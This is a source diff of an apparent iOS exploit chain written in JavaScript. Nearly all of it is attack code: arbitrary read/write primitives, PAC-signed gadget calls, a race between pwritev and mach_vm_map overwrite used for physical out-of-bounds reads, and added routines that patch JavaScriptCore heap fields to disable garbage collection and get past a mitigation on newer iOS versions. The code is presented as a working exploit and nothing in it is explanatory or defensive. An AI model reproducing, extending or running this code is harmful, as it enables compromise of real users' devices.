@@ -460,7 +460,6 @@
   // tcall uses tcall_RLG/tcall_CRLG gadgets that preserve control flow.
   const tcall_DG_call_context = 0x0F45n;
   const tcall_DG_return_context = 0x48D8n;
-  let tcall_free_thread = 0n;  // pthread_t of the free thread
 
   function tcall_create_stack(stack_size) {
     let total_stack_size = stack_size + 2n * 0x4000n;
@@ -777,7 +776,6 @@
   let race_sync_ptr = 0n;
   let free_thread_jsthread = 0n;
   let free_thread_arg = 0n;
-  let js_thread_spawn_available = false;
   function init_target_file() {
     let _CS_DARWIN_USER_TEMP_DIR = 65537n;
     read_file_path = calloc(1n, 1024n);
@@ -818,6 +816,7 @@
         executable_name = executable_path;
       }
     }
+    // === Spawn persistent free_thread via js_thread_spawn (original DarkSword approach) ===
     free_thread_arg = calloc(1n, PAGE_SIZE);
     LOG("[+] free_thread_arg: " + free_thread_arg.hex());
     free_thread_start_ptr = free_thread_arg;
@@ -827,7 +826,6 @@
     target_object_offset_sync_ptr = free_thread_arg + 0x20n;
     go_sync_ptr = free_thread_arg + 0x28n;
     race_sync_ptr = free_thread_arg + 0x30n;
-    // === Spawn persistent free_thread via js_thread_spawn (original DarkSword approach) ===
     uwrite64(_marker_surface + 0x3F08n, 0x4a5331000000000n); // "JS1"
     try {
       let ft_ctx = objc_alloc_init(jsc_class);
@@ -848,7 +846,7 @@
       let tctrl8 = uread64(objectForKeyedSubscript(ft_ctx, cfstr_control_array_8) + 0x8n);
       uwrite64(tctrl8 + 0x10n, trw8 + 0x10n);
       uwrite64(_marker_surface + 0x3F08n, 0x4a5334000000000n); // "JS4"
-      // Spawn persistent free_thread with full DarkSword script
+      // Spawn persistent free_thread with GC protection + cmp8_wait_for_change sync
       let free_thread_js = "fcall_init();\n" +
         "let PAGE_SIZE    = 0x4000n;\n" +
         "let KERN_SUCCESS = 0n;\n" +
@@ -861,6 +859,29 @@
         "  return fcall(MACH_VM_MAP, target_task, address, size, mask, flags, object, offset, copy, cur_protection | max_protection << 32n, inheritance);\n" +
         "}\n" +
         "function mach_task_self() { return 0x203n; }\n" +
+        // GC protection: prevent GC from calling thread_get_state (banned by autobox on iOS >=18.4)
+        "function disable_gc() {\n" +
+        "  let vm = uread64(uread64(addrof(globalThis) + 0x10n) + 0x38n);\n" +
+        "  let heap = vm + 0xc0n;\n" +
+        "  let isSafeToCollect = heap + 0x241n;\n" +
+        "  uwrite64(isSafeToCollect, 0n);\n" +
+        "}\n" +
+        "function enable_gc() {\n" +
+        "  let vm = uread64(uread64(addrof(globalThis) + 0x10n) + 0x38n);\n" +
+        "  let heap = vm + 0xc0n;\n" +
+        "  let isSafeToCollect = heap + 0x241n;\n" +
+        "  uwrite64(isSafeToCollect, 1n);\n" +
+        "}\n" +
+        "function disarm_gc() {\n" +
+        "  let vm = uread64(uread64(addrof(globalThis) + 0x10n) + 0x38n);\n" +
+        "  let heap = vm + 0xc0n;\n" +
+        "  let m_threadGroup = uread64(heap + 0x198n);\n" +
+        "  let threads = uread64(m_threadGroup);\n" +
+        "  uwrite64(threads + 0x20n, 0x0n);\n" +
+        "}\n" +
+        "disable_gc();\n" +
+        "disarm_gc();\n" +
+        "enable_gc();\n" +
         "let shared_mem = thread_arg;\n" +
         "let free_thread_start_ptr = shared_mem;\n" +
         "let free_target_sync_ptr = shared_mem + 0x8n;\n" +
@@ -886,7 +907,6 @@
       // Wait for free_thread to initialize (it reads free_target from shared_mem)
       usleep(200000n); // 200ms
       uwrite64(_marker_surface + 0x3F80n, 0x4a53534b00000000n); // "JSSK" permanent
-      js_thread_spawn_available = true;
     } catch(e) {
       uwrite64(_marker_surface + 0x3F08n, 0x4a53455200000000n); // "JSER"
       uwrite64(_marker_surface + 0x3F80n, 0x4a53455200000000n); // "JSER" permanent
@@ -906,13 +926,6 @@
     uwrite64(_marker_surface + 0x3F38n, 0x54434c4c4f4b0000n); // "TCLOK\0\0\0" — tcall init done
     uwrite64(_marker_surface + 0x3F08n, 0x5049303700000000n); // "PI07\0\0\0\0"
   }
-  // Pre-allocate stack args for mach_vm_map and rqtp at IIFE scope
-  // (spawn_overwrite_thread is also at IIFE scope and needs these)
-  mach_vm_map_stack_args = calloc(1n, 16n);
-  uwrite64(mach_vm_map_stack_args, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
-  uwrite64(mach_vm_map_stack_args + 8n, VM_INHERIT_NONE);
-  rqtp = calloc(1n, 16n);
-  uwrite64(rqtp + 8n, 500n); // 500us nanosleep
   let default_file_content = calloc(1n, target_file_size);
   memset_pattern8(default_file_content, get_bigint_addr(random_marker), target_file_size);
   function create_target_file(path) {
@@ -975,84 +988,6 @@
   let iov = calloc(1n, 0x10n);
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
-  // Spawn a tcall thread that calls mach_vm_map(OVERWRITE) with the given MO.
-  // The thread runs: nanosleep(500us) → mach_vm_map(OVERWRITE) → return
-  // Returns the pthread_t for joining.
-  let _cleanup_stack2_base = 0n;
-  let _cleanup_stack2_size = 0n;
-  let _cleanup_attr = 0n;
-  function spawn_overwrite_thread(mo, mo_offset) {
-    uwrite64(_marker_surface + 0x3F28n, 0x5350310000000000n); // "SP1\0" — enter spawn_overwrite_thread
-    let control_stack_size = 8n * 0x4000n;
-    let data_stack_size = 8n * 0x4000n;
-    let control_stack = tcall_create_stack(control_stack_size);
-    if (!control_stack) { LOG("[-] control_stack alloc failed"); return 0n; }
-    let data_stack = tcall_create_stack(data_stack_size);
-    if (!data_stack) { LOG("[-] data_stack alloc failed"); return 0n; }
-    // Save data_stack base/size for cleanup after thread runs (don't free control_stack — it's pthread's stack)
-    _cleanup_stack2_base = data_stack.bottom - 0x4000n;
-    _cleanup_stack2_size = data_stack_size + 2n * 0x4000n;
-    tcall_setup_control_stack(control_stack);
-    tcall_setup_data_stack(data_stack);
-    uwrite64(_marker_surface + 0x3F28n, 0x5350320000000000n); // "SP2\0" — stacks ready
-    let attr = calloc(1n, 64n);
-    _cleanup_attr = attr;
-    pthread_attr_init(attr);
-    pthread_attr_setstacksize(attr, control_stack_size);
-    pthread_attr_setstackaddr(attr, control_stack.current);
-    tcall_adjust_control_stack(control_stack);
-    tcall_init_call(control_stack);
-    uwrite64(_marker_surface + 0x3F28n, 0x5350330000000000n); // "SP3\0" — init_call done
-    // Dump tcall gadgets BEFORE tcall_insert_call (to diagnose if gadgets are 0)
-    uwrite64(_marker_surface + 0x3F40n, tcall_RLG);
-    uwrite64(_marker_surface + 0x3F48n, tcall_CRLG);
-    uwrite64(_marker_surface + 0x3F50n, tcall_CSSG);
-    uwrite64(_marker_surface + 0x3F58n, tcall_DSSG);
-    uwrite64(_marker_surface + 0x3F60n, tcall_X0LG);
-    uwrite64(_marker_surface + 0x3F30n, tcall_DG);
-    uwrite64(_marker_surface + 0x3F28n, 0x5350333000000000n); // "SP33" — gadget dump done
-    // Test pacia with one gadget to verify signing works before tcall_insert_call
-    let _test_signed = pacia(tcall_DSSG, 0n);
-    uwrite64(_marker_surface + 0x3F28n, 0x5350333400000000n); // "SP34" — pacia test done
-    uwrite64(_marker_surface + 0x3F68n, _test_signed);
-    // Verify NANOSLEEP and rqtp are valid before calling tcall_insert_call
-    uwrite64(_marker_surface + 0x3F70n, NANOSLEEP);
-    uwrite64(_marker_surface + 0x3F78n, rqtp);
-    uwrite64(_marker_surface + 0x3F28n, 0x5350333500000000n); // "SP35" — about to call tcall_insert_call
-    // NO nanosleep — do mach_vm_map immediately to race with pwritev
-    // Stack args: [sp+0]=cur_prot|max_prot<<32, [sp+8]=inheritance
-    // MUST write stack args at data_stack.current BEFORE tcall_insert_call,
-    // because tcall_insert_call captures data_stack.current as sp.
-    // ARM64 expects stack args at [sp+0], [sp+8], so sp must point TO the args.
-    uwrite64(data_stack.current, VM_PROT_DEFAULT | (VM_PROT_DEFAULT << 32n));
-    uwrite64(data_stack.current + 8n, VM_INHERIT_NONE);
-    tcall_insert_call(control_stack, data_stack, true, MACH_VM_MAP,
-      mach_task_self(),                     // x0: target_task
-      get_bigint_addr(pc_address),          // x1: *address
-      pc_size,                              // x2: size
-      0n,                                   // x3: mask
-      VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE,  // x4: flags
-      mo,                                   // x5: object (memory object)
-      mo_offset,                            // x6: offset
-      0n                                    // x7: copy
-    );
-    uwrite64(_marker_surface + 0x3F28n, 0x5350350000000000n); // "SP5\0" — mach_vm_map inserted
-    let thread = tcall_create_thread(attr);
-    uwrite64(_marker_surface + 0x3F28n, 0x5350360000000000n); // "SP6\0" — thread created
-    return thread;
-  }
-
-  function wait_race_sync(max_wait = 200000n) {
-    let wait_count = 0n;
-    while (uread64(race_sync_ptr) == 1n) {
-      usleep(10n);
-      wait_count++;
-      if (wait_count > max_wait) {
-        return false;
-      }
-    }
-    return true;
-  }
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
     uwrite64(target_object_sync_ptr, mo);
     uwrite64(target_object_offset_sync_ptr, mo_offset);
@@ -1065,21 +1000,11 @@
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
       w = pwritev(read_fd, iov, 1n, 0x3f00n);
-      uwrite64(_marker_surface + 0x3F18n, w); // pwritev return
-      // Poll with timeout (2 seconds)
-      let wait_count = 0n;
-      while (uread64(race_sync_ptr) == 1n) {
-        usleep(1n);
-        wait_count++;
-        if (wait_count > 2000000n) {
-          uwrite64(_marker_surface + 0x3F30n, 0x544d4f5554000000n); // "TMOU"
-          uwrite64(target_object_sync_ptr, 0n);
-          return 1n;
-        }
-      }
-      uwrite64(_marker_surface + 0x3F30n, try_idx); // try_idx after sync
+      cmp8_wait_for_change(race_sync_ptr, 1);
       let kr = mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
-      if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map failed!!!"); exit(0n); }
+      if (kr != KERN_SUCCESS) { LOG("[-] mach_vm_map restore failed!!!"); exit(0n); }
+      uwrite64(_marker_surface + 0x3F18n, w); // pwritev return
+      uwrite64(_marker_surface + 0x3F30n, try_idx); // try_idx
       if (w == 0xFFFFFFFFFFFFFFFFn) {
         let r = pread(read_fd, buffer, size, 0x3f00n + offset);
         let marker = uread64(buffer);
@@ -1088,8 +1013,6 @@
           success_read_count += 0x1n;
           if (try_idx > highiest_success_idx) { highiest_success_idx = try_idx; }
           break;
-        } else {
-          usleep(1n);
         }
       }
       if (try_idx == 500n) { break; }
@@ -1115,7 +1038,7 @@
     for (let try_idx = 0n; try_idx < 20n; try_idx++) {
       uwrite64(race_sync_ptr, 1n);
       preadv(write_fd, iov, 1n, 0x3f00n);
-      wait_race_sync();
+      cmp8_wait_for_change(race_sync_ptr, 1);
       mach_vm_map(mach_task_self(), get_bigint_addr(pc_address), pc_size, 0n, VM_FLAGS_FIXED | VM_FLAGS_OVERWRITE, pc_object, 0n, 0n, VM_PROT_DEFAULT, VM_PROT_DEFAULT, VM_INHERIT_NONE);
     }
     uwrite64(target_object_sync_ptr, 0n);
